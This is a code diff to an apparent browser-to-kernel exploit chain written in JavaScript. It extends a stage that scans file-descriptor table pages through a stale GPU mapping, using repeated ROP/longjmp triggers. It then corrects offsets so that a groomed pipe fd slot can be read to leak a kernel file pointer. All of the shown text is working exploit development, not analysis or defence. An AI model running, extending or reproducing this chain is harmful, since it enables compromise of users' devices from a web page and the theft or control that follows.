@@ -2844,6 +2844,30 @@ return;
     const p12fdPgSum = p12fdAll.map((s, i) => `p${i}=${s.pays}/${s.ptrs}/${s.nz.toString(16)}/${s.qoff8.toString(16)}`).join(',');
     const p12fdEntries = p12fdAll.map((s, i) => ({ s, i })).
       filter((x) => x.s.pays > 0 && x.s.sampleOff >= 0 && x.s.sampleQ0 > 0n);
+    // Deep chunk pass (issue #120): the scans above read chunk 0 of each 16 KiB
+    // donor page only. fd-table entries are 64 bytes, so a 16 KiB page holds
+    // 256 of them; when WebContent has >= 64 fds open the PAY entries start at
+    // offset P*64 >= 0x1000 and live in chunk 1..3, which chunk 0 never sees.
+    // Scan the remaining chunks before giving up with P12FD_ENTRY_MISS.
+    if (p12fdEntries.length === 0) {
+      for (let p12fdChunk = 1; p12fdChunk < 4 && p12fdEntries.length === 0; p12fdChunk++) {
+        for (let p12fdPage = 0; p12fdPage < 48 && p12fdEntries.length === 0; p12fdPage++) {
+          stage_write64(stage_view, p12_dst_off, 0xDEADBEEFCAFEBABEn);
+          p12_setup_gpu_copy(p12v_va + p12fdPage * 0x4000 + p12fdChunk * 0x1000, 0x1000);
+          triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+          const p12fdDeep = p12fdScan();
+          probePost('p12fd-deep', `page=${p12fdPage}|chunk=${p12fdChunk}|pays=${p12fdDeep.pays}|ptrs=${p12fdDeep.ptrs}|nz=${p12fdDeep.nz.toString(16)}`);
+          if (p12fdDeep.pays > 0 && p12fdDeep.sampleOff >= 0 && p12fdDeep.sampleQ0 > 0n) {
+            // Fold the chunk base into sampleOff so the page-relative offset
+            // (e.i * 0x4000 + sampleOff) below keeps working unchanged.
+            p12fdDeep.sampleOff += p12fdChunk * 0x1000;
+            p12fdDeep.sample = '0x' + p12fdDeep.sampleQ0.toString(16) + '@0x' + p12fdDeep.sampleOff.toString(16);
+            p12fdEntries.push({ s: p12fdDeep, i: p12fdPage });
+          }
+        }
+      }
+    }
     if (p12fdEntries.length === 0) {
       verdict(`P12FD_ENTRY_MISS|${p12fdPgSum}`, 'fail');
       return;
@@ -3157,10 +3181,14 @@ const p12fdRecon = (rawLo, raw3) => {
 // Stage 1: free an adjacent active-page fd slot, then pipe2 so its second
 // fd lands exactly in that slot (dup2 and F_DUPFD are blocked in WebContent).
 const p12fdPipeFdsOff = p12_map_off + 0x2400;
-let p12fdTgtOff = p12fdActive.s.sampleOff + 0x30;
+// sampleOff is page-relative and may now be in chunk 1..3 (deep scan). The
+// 4 KiB chunk that holds the entry is read from p12v_va + i*0x4000 + chunk.
+const p12fdActiveChunk = p12fdActive.s.sampleOff & ~0xfff;
+const p12fdActiveOff = p12fdActive.s.sampleOff - p12fdActiveChunk;
+let p12fdTgtOff = p12fdActiveOff + 0x30;
 let p12fdTgtFd = p12fdHitFd + 1;
 if (p12fdTgtOff + 0x18 > 0x1000) {
-  p12fdTgtOff = p12fdActive.s.sampleOff - 0x30;
+  p12fdTgtOff = p12fdActiveOff - 0x30;
   p12fdTgtFd = p12fdHitFd - 1;
 }
 if (p12fdTgtOff < 0 || p12fdTgtFd < 0) { if (!p12fdActiveRestored) { p12fdRestorePrepList([p12fdActive]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdActiveRestored = true; } verdict('P12FD_TGTFAIL', 'fail'); return; }
@@ -3191,7 +3219,7 @@ const p12fdOwnL = stage_view.getUint32(RESULT_OFF, true), p12fdOwnH = stage_view
 probePost('p12fd-sigio-set', `pid=0x${hex32(p12fdPid)}|sigFd=${p12fdSigFd}|ioctl_fiosetown=0x${hex32(p12fdOwnH)}${hex32(p12fdOwnL)}`);
 if (p12fdOwnL !== 0 || p12fdOwnH !== 0) { if (!p12fdActiveRestored) { p12fdRestorePrepList([p12fdActive]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdActiveRestored = true; } verdict('P12FD_SIGIO_FAIL|ioctl', 'fail'); return; }
 // Stage 2: GPU-read the active page from the stale mapping to obtain the pipe struct file*.
-p12_setup_gpu_copy(p12v_va + p12fdActive.i * 0x4000, 0x1000);
+p12_setup_gpu_copy(p12v_va + p12fdActive.i * 0x4000 + p12fdActiveChunk, 0x1000);
 triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
 const p12fdGpL = stage_view.getUint32(RESULT_OFF, true), p12fdGpH = stage_view.getUint32(RESULT_OFF + 4, true);
 p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
